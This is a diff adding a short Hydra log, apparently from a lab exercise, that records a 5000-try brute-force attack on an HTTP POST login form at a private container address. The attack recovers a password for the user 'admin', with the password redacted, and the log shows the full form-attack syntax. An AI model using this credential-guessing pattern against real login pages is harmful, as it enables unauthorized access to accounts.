@@ -1,0 +1,9 @@
+Hydra v9.7 (c) 2023 by van Hauser/THC & David Maciejak - Please do not use in military or secret service organizations, or for illegal purposes (this is non-binding, these *** ignore laws and ethics anyway).
+
+Hydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2026-12-02 16:25:24
+[DATA] max 16 tasks per 1 server, overall 16 tasks, 5000 login tries (l:1/p:5000), ~313 tries per task
+[DATA] attacking http-post-form://172.17.0.2:80/login.php:username=^USER^&password=^PASS^:F=Credenciales de acceso incorrectas
+[80][http-post-form] host: 172.17.0.2   misc: /login.php:username=^USER^&password=^PASS^:F=Credenciales de acceso incorrectas   login: admin   password: REDACTADO
+[STATUS] attack finished for 172.17.0.2 (valid pair found)
+1 of 1 target successfully completed, 1 valid password found
+Hydra (https://github.com/vanhauser-thc/thc-hydra) finished at 2026-12-02 16:26:10
